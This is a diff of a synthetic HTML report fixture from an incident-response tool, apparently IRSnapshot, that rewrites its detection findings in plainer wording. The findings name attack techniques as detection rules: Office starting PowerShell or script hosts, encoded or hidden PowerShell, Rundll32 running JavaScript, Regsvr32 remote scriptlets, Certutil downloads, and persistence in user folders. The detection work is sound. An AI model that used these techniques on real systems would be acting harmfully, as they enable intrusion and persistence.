-}</pre></details><h3>services · 1 items</h3><details id="artifact-00000000-0000-0000-0000-000000000005"><summary>services · 00000000-0000-0000-0000-000000000005</summary><pre>{
+}</pre></details><h3>Services: 1 record</h3><details><summary>ExampleService <span class="muted">· 00000000-0000-0000-0000-000000000005</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000005">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000005&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;services&#34;,
@@ -643,7 +614,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;startup_type&#34;: &#34;automatic&#34;,
   &#34;username&#34;: &#34;LocalSystem&#34;,
   &#34;pid&#34;: null
-}</pre></details><h3>scheduled_tasks · 1 items</h3><details id="artifact-00000000-0000-0000-0000-000000000006"><summary>scheduled_tasks · 00000000-0000-0000-0000-000000000006</summary><pre>{
+}</pre></details><h3>Scheduled tasks: 1 record</h3><details><summary>\Examples\ExampleTask <span class="muted">· 00000000-0000-0000-0000-000000000006</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000006">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000006&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;scheduled_tasks&#34;,
@@ -680,7 +651,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
       &#34;repetition_interval&#34;: null
     }
   ]
-}</pre></details><h3>persistence · 3 items</h3><details id="artifact-00000000-0000-0000-0000-000000000007"><summary>persistence · 00000000-0000-0000-0000-000000000007</summary><pre>{
+}</pre></details><h3>Persistence: 3 records</h3><details><summary>ExampleService (service) <span class="muted">· 00000000-0000-0000-0000-000000000007</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000007">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000007&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;persistence&#34;,
@@ -695,7 +666,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;enabled&#34;: true,
   &#34;source_artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000005&#34;,
   &#34;action_index&#34;: null
-}</pre></details><details id="artifact-00000000-0000-0000-0000-000000000008"><summary>persistence · 00000000-0000-0000-0000-000000000008</summary><pre>{
+}</pre></details><details><summary>ExampleStartup (run key) <span class="muted">· 00000000-0000-0000-0000-000000000008</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000008">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000008&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;persistence&#34;,
@@ -710,7 +681,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;enabled&#34;: true,
   &#34;source_artifact_id&#34;: null,
   &#34;action_index&#34;: null
-}</pre></details><details id="artifact-00000000-0000-0000-0000-000000000009"><summary>persistence · 00000000-0000-0000-0000-000000000009</summary><pre>{
+}</pre></details><details><summary>ExampleTask (scheduled task) <span class="muted">· 00000000-0000-0000-0000-000000000009</span></summary><pre id="artifact-00000000-0000-0000-0000-000000000009">{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000009&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;persistence&#34;,
@@ -725,7 +696,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   &#34;enabled&#34;: false,
   &#34;source_artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000006&#34;,
   &#34;action_index&#34;: 0
-}</pre></details>
+}</pre></details><h3>Microsoft Defender: not captured</h3><p>This snapshot was made before this evidence was collected.</p><h3>Files: not captured</h3><p>This snapshot was made before this evidence was collected.</p>
 <details><summary>Path interpretation context</summary><pre>{
   &#34;known_paths&#34;: [
     {
@@ -783,17 +754,17 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
   ]
 }</pre></details>
 <details><summary>Complete analysis relationships and metadata</summary><pre>{
-  &#34;schema_version&#34;: &#34;1.1&#34;,
+  &#34;schema_version&#34;: &#34;1.2&#34;,
   &#34;snapshot_id&#34;: &#34;00000000-0000-0000-0000-0000000000c8&#34;,
-  &#34;ruleset_version&#34;: &#34;1.1.0&#34;,
+  &#34;ruleset_version&#34;: &#34;1.2.0&#34;,
   &#34;complete&#34;: true,
   &#34;findings&#34;: [
     {
       &#34;finding_id&#34;: &#34;de00d72e-d9b0-5d29-8cd7-ebbbecee24a0&#34;,
       &#34;rule_id&#34;: &#34;IRS-P003&#34;,
-      &#34;title&#34;: &#34;Office spawned PowerShell&#34;,
+      &#34;title&#34;: &#34;Office program started PowerShell&#34;,
       &#34;severity&#34;: &#34;high&#34;,
-      &#34;description&#34;: &#34;A recognized Office basename directly parented a PowerShell host with a temporally consistent link. Legitimate Office automation can do this; basename evidence does not verify the publisher or establish exploitation.&#34;,
+      &#34;description&#34;: &#34;An Office program started PowerShell, according to the parent process and start times that Windows reported. Legitimate Office automation can do this. Office was recognized by file name only, so this does not verify the publisher or prove an attack.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-000000000582&#34;,
         &#34;00000000-0000-0000-0000-00000000058c&#34;
@@ -857,9 +828,9 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
     {
       &#34;finding_id&#34;: &#34;d0a3d96b-4c7f-5044-bae5-60629b9f11cb&#34;,
       &#34;rule_id&#34;: &#34;IRS-P005&#34;,
-      &#34;title&#34;: &#34;Office spawned script host&#34;,
+      &#34;title&#34;: &#34;Office program started a script host&#34;,
       &#34;severity&#34;: &#34;high&#34;,
-      &#34;description&#34;: &#34;A recognized Office basename directly parented a Windows script host with a temporally consistent link. Legitimate scripted workflows exist; basename evidence does not verify the publisher or characterize script contents.&#34;,
+      &#34;description&#34;: &#34;An Office program started a Windows script host, according to the parent process and start times that Windows reported. Legitimate scripts are started this way too. Office was recognized by file name only, so this does not verify the publisher or show what the script does.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-000000000582&#34;,
         &#34;00000000-0000-0000-0000-00000000058e&#34;
@@ -919,9 +890,9 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
     {
       &#34;finding_id&#34;: &#34;e012b803-804d-5d47-8c0d-fab8f6cd0013&#34;,
       &#34;rule_id&#34;: &#34;IRS-P009&#34;,
-      &#34;title&#34;: &#34;Rundll32 JavaScript/mshtml form&#34;,
+      &#34;title&#34;: &#34;Rundll32 given JavaScript to run&#34;,
       &#34;severity&#34;: &#34;high&#34;,
-      &#34;description&#34;: &#34;Rundll32 used an explicit JavaScript/mshtml RunHTMLApplication form. This rule does not match a normal DLL/export invocation and does not interpret or execute the later script data.&#34;,
+      &#34;description&#34;: &#34;Rundll32 was started in a form that runs JavaScript through mshtml (RunHTMLApplication). A normal DLL call does not match this rule. IRSnapshot did not interpret or run the script.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-0000000005a1&#34;
       ],
@@ -961,9 +932,9 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
     {
       &#34;finding_id&#34;: &#34;732dcb11-4857-5f33-a8d4-367d7b77d400&#34;,
       &#34;rule_id&#34;: &#34;IRS-P010&#34;,
-      &#34;title&#34;: &#34;Regsvr32 remote scriptlet form&#34;,
+      &#34;title&#34;: &#34;Regsvr32 given a remote script&#34;,
       &#34;severity&#34;: &#34;high&#34;,
-      &#34;description&#34;: &#34;Regsvr32 combined a remote /i: argument with scrobj.dll. Normal local component registration does not satisfy this form; the evidence still does not prove execution.&#34;,
+      &#34;description&#34;: &#34;Regsvr32 was given a remote address (/i:) together with scrobj.dll, a form that can run a remote script. Normal registration of a local component does not match this rule. This does not prove that the script ran.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-0000000005a2&#34;
       ],
@@ -1015,7 +986,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
       &#34;rule_id&#34;: &#34;IRS-R003&#34;,
       &#34;title&#34;: &#34;Service executable in a user-writable directory&#34;,
       &#34;severity&#34;: &#34;high&#34;,
-      &#34;description&#34;: &#34;A service command&#39;s explicit executable is in a conventional user-writable location identified from captured roots. This lexical heuristic does not establish an exploitable ACL or malicious service; development tools and per-user service software are plausible benign explanations.&#34;,
+      &#34;description&#34;: &#34;A service is set to run a program from a folder that users can normally write to. Development tools and per-user software do this legitimately. Only the path was checked. This does not show that the folder&#39;s permissions are weak or that the service is malicious.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-000000000005&#34;
       ],
@@ -1048,7 +1019,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
         {
           &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000005&#34;,
           &#34;field&#34;: &#34;path_basis&#34;,
-          &#34;value&#34;: &#34;The normalized path is within a captured local_appdata root; this is a lexical location hint, not an ACL or trust decision.&#34;,
+          &#34;value&#34;: &#34;The path is inside the Local AppData folder. Only the path was compared, not the folder&#39;s permissions.&#34;,
           &#34;explanation&#34;: &#34;Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.&#34;
         },
         {
@@ -1082,7 +1053,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
       &#34;rule_id&#34;: &#34;IRS-P001&#34;,
       &#34;title&#34;: &#34;PowerShell encoded command&#34;,
       &#34;severity&#34;: &#34;medium&#34;,
-      &#34;description&#34;: &#34;A PowerShell host EncodedCommand option obscures casual inspection of the command. Legitimate automation can also use encoded commands, so review the surrounding workflow.&#34;,
+      &#34;description&#34;: &#34;PowerShell was given an encoded command, which cannot be read at a glance. Legitimate automation also uses encoded commands, so check what started it and why.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-00000000058c&#34;
       ],
@@ -1135,9 +1106,9 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
     {
       &#34;finding_id&#34;: &#34;8e8092df-9ef3-5c75-a7bb-83458a7fc9b7&#34;,
       &#34;rule_id&#34;: &#34;IRS-P004&#34;,
-      &#34;title&#34;: &#34;Office spawned command shell&#34;,
+      &#34;title&#34;: &#34;Office program started a command shell&#34;,
       &#34;severity&#34;: &#34;medium&#34;,
-      &#34;description&#34;: &#34;A recognized Office basename directly parented cmd.exe with a temporally consistent link. Legitimate Office automation can launch a shell; basename evidence does not verify the publisher or establish exploitation.&#34;,
+      &#34;description&#34;: &#34;An Office program started a command prompt (cmd.exe), according to the parent process and start times that Windows reported. Legitimate Office automation can do this. Office was recognized by file name only, so this does not verify the publisher or prove an attack.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-000000000582&#34;,
         &#34;00000000-0000-0000-0000-00000000058d&#34;
@@ -1201,7 +1172,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
       &#34;rule_id&#34;: &#34;IRS-P006&#34;,
       &#34;title&#34;: &#34;Process executable in TEMP&#34;,
       &#34;severity&#34;: &#34;medium&#34;,
-      &#34;description&#34;: &#34;The captured executable path is in an identified TEMP directory. Installers and updaters commonly execute there, so the location warrants review but is not a trust conclusion.&#34;,
+      &#34;description&#34;: &#34;The program runs from a TEMP folder. Installers and updaters often do this, so the location is a reason to look closer. It does not show whether the program can be trusted.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-000000000596&#34;
       ],
@@ -1218,7 +1189,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
         {
           &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000596&#34;,
           &#34;field&#34;: &#34;path_basis&#34;,
-          &#34;value&#34;: &#34;The normalized path is within a captured temp root; this is a lexical location hint, not an ACL or trust decision.&#34;,
+          &#34;value&#34;: &#34;The path is inside the TEMP folder. Only the path was compared, not the folder&#39;s permissions.&#34;,
           &#34;explanation&#34;: &#34;Classifier basis; this makes no ACL, trust, or existence claim.&#34;
         },
         {
@@ -1238,9 +1209,9 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
     {
       &#34;finding_id&#34;: &#34;88fc97da-e34f-5d70-bf68-7b8c57c26985&#34;,
       &#34;rule_id&#34;: &#34;IRS-P008&#34;,
-      &#34;title&#34;: &#34;Certutil remote forced retrieval&#34;,
+      &#34;title&#34;: &#34;Certutil used with a download command&#34;,
       &#34;severity&#34;: &#34;medium&#34;,
-      &#34;description&#34;: &#34;Certutil combined -urlcache and forced retrieval with a standalone HTTP(S) source. Legitimate certificate administration can fetch remote material, so review the source and workflow.&#34;,
+      &#34;description&#34;: &#34;Certutil was told to fetch a file from a web address (-urlcache with forced retrieval). Legitimate certificate administration can do this, so review the address and who ran the command.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-0000000005a0&#34;
       ],
@@ -1294,9 +1265,9 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
     {
       &#34;finding_id&#34;: &#34;f176aa58-0223-573f-a24b-2b7b96172e38&#34;,
       &#34;rule_id&#34;: &#34;IRS-R001&#34;,
-      &#34;title&#34;: &#34;Run-key target in a user-writable directory&#34;,
+      &#34;title&#34;: &#34;Startup entry runs a program from a user folder&#34;,
       &#34;severity&#34;: &#34;medium&#34;,
-      &#34;description&#34;: &#34;A Run-key command has an explicit executable or supported script target in a conventional user-writable location identified from captured roots. This is a lexical heuristic; legitimate logon software can use the same locations.&#34;,
+      &#34;description&#34;: &#34;A Run key is set to start a program or script from a folder that users can normally write to. Legitimate software that starts at logon uses the same folders. Only the path was checked, not the folder&#39;s permissions.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-000000000008&#34;
       ],
@@ -1323,7 +1294,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
         {
           &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000008&#34;,
           &#34;field&#34;: &#34;path_basis&#34;,
-          &#34;value&#34;: &#34;The normalized path is within a captured appdata root; this is a lexical location hint, not an ACL or trust decision.&#34;,
+          &#34;value&#34;: &#34;The path is inside the AppData folder. Only the path was compared, not the folder&#39;s permissions.&#34;,
           &#34;explanation&#34;: &#34;Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.&#34;
         },
         {
@@ -1357,7 +1328,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
       &#34;rule_id&#34;: &#34;IRS-R002&#34;,
       &#34;title&#34;: &#34;Scheduled-task target in AppData or TEMP&#34;,
       &#34;severity&#34;: &#34;medium&#34;,
-      &#34;description&#34;: &#34;One or more scheduled-task actions have an explicit executable or supported script target in conventional AppData or TEMP locations identified from captured roots. This is a lexical heuristic; legitimate per-user automation can use these locations.&#34;,
+      &#34;description&#34;: &#34;A scheduled task is set to start a program or script from AppData or TEMP. Legitimate per-user automation uses these folders too. Only the path was checked, not the folder&#39;s permissions.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-000000000006&#34;
       ],
@@ -1396,13 +1367,13 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
         {
           &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000006&#34;,
           &#34;field&#34;: &#34;actions[0].path_basis&#34;,
-          &#34;value&#34;: &#34;The normalized path is within a captured appdata root; this is a lexical location hint, not an ACL or trust decision.&#34;,
+          &#34;value&#34;: &#34;The path is inside the AppData folder. Only the path was compared, not the folder&#39;s permissions.&#34;,
           &#34;explanation&#34;: &#34;Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.&#34;
         },
         {
           &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000006&#34;,
           &#34;field&#34;: &#34;actions[1].path_basis&#34;,
-          &#34;value&#34;: &#34;The normalized path is within a captured temp root; this is a lexical location hint, not an ACL or trust decision.&#34;,
+          &#34;value&#34;: &#34;The path is inside the TEMP folder. Only the path was compared, not the folder&#39;s permissions.&#34;,
           &#34;explanation&#34;: &#34;Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.&#34;
         },
         {
@@ -1478,7 +1449,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
       &#34;rule_id&#34;: &#34;IRS-P002&#34;,
       &#34;title&#34;: &#34;PowerShell hidden window&#34;,
       &#34;severity&#34;: &#34;low&#34;,
-      &#34;description&#34;: &#34;A PowerShell host explicitly requested a hidden window. Legitimate background automation also uses hidden windows, so this is a review hint rather than a verdict.&#34;,
+      &#34;description&#34;: &#34;PowerShell was told to hide its window. Legitimate background automation does this too, so this is a reason to look closer, not a verdict.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-00000000058c&#34;
       ],
@@ -1527,7 +1498,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
       &#34;rule_id&#34;: &#34;IRS-P007&#34;,
       &#34;title&#34;: &#34;Process executable in AppData&#34;,
       &#34;severity&#34;: &#34;low&#34;,
-      &#34;description&#34;: &#34;The captured executable is in AppData, outside the conventional Local AppData Programs subtree and any more-specific TEMP classification. Legitimate per-user applications commonly use AppData; this lexical heuristic does not measure trust or ACLs.&#34;,
+      &#34;description&#34;: &#34;The program runs from AppData, outside the usual Local AppData Programs folder and outside TEMP. Legitimate per-user applications often use AppData. Only the path was checked, not the folder&#39;s permissions or whether the program can be trusted.&#34;,
       &#34;artifact_ids&#34;: [
         &#34;00000000-0000-0000-0000-000000000597&#34;
       ],
@@ -1544,7 +1515,7 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
         {
           &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000597&#34;,
           &#34;field&#34;: &#34;path_basis&#34;,
-          &#34;value&#34;: &#34;The normalized path is within a captured appdata root; this is a lexical location hint, not an ACL or trust decision.&#34;,
+          &#34;value&#34;: &#34;The path is inside the AppData folder. Only the path was compared, not the folder&#39;s permissions.&#34;,
           &#34;explanation&#34;: &#34;Classifier basis; this makes no ACL, trust, or existence claim.&#34;
         },
         {
@@ -1920,8 +1891,36 @@ Write-Output &#34;Synthetic fixture only&#34;</pre>
       &#34;artifact_ids&#34;: []
     }
   ],
-  &#34;issues&#34;: []
+  &#34;issues&#34;: [],
+  &#34;file_check&#34;: {
+    &#34;state&#34;: &#34;not_captured&#34;,
+    &#34;read&#34;: 0,
+    &#34;not_read&#34;: 0,
+    &#34;reasons&#34;: {},
+    &#34;sources_not_reached&#34;: 0
+  },
+  &#34;malware_list&#34;: {
+    &#34;state&#34;: &#34;not_supplied&#34;,
+    &#34;list_name&#34;: null,
+    &#34;list_sha256&#34;: null,
+    &#34;rows_accepted&#34;: 0,
+    &#34;rows_rejected&#34;: 0,
+    &#34;files_compared&#34;: 0,
+    &#34;files_matched&#34;: 0
+  },
+  &#34;defender_check&#34;: {
+    &#34;state&#34;: &#34;not_captured&#34;,
+    &#34;history&#34;: &#34;not_read&#34;,
+    &#34;definitions_age_days&#34;: null,
+    &#34;detections&#34;: 0,
+    &#34;not_removed&#34;: 0,
+    &#34;superseded&#34;: 0,
+    &#34;allowed_list&#34;: &#34;not_read&#34;,
+    &#34;allowed_threats&#34;: 0,
+    &#34;allowed_levels&#34;: []
+  }
 }</pre></details>
 </section>
-</main><footer class="muted">IRSnapshot · Evidence for analyst review. Location and command heuristics require context; unsupported grammar and collection gaps limit conclusions.</footer>
+</div>
+</main><footer class="end">End of report</footer>
 </body></html>
